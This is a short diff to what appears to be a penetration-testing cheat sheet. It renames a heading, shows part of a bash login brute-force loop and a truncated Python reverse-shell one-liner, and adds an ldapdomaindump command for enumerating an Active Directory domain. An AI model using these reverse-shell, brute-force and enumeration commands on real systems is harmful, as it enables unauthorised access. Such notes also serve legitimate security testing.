@@ -389,7 +389,7 @@ python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOC
 
 ```
 ---
-Cool customizable bruteforce script
+Cool random stuff
 ```
 #!/bin/bash
 
@@ -412,6 +412,10 @@ while IFS= read -r username; do
         echo "Login failed for user: $username"
     fi
 done < userz.txt
+```
+
+```
+$ ldapdomaindump ldap://<ip> -u 'domain\username' -p 'password' 
 ```
 
 ---
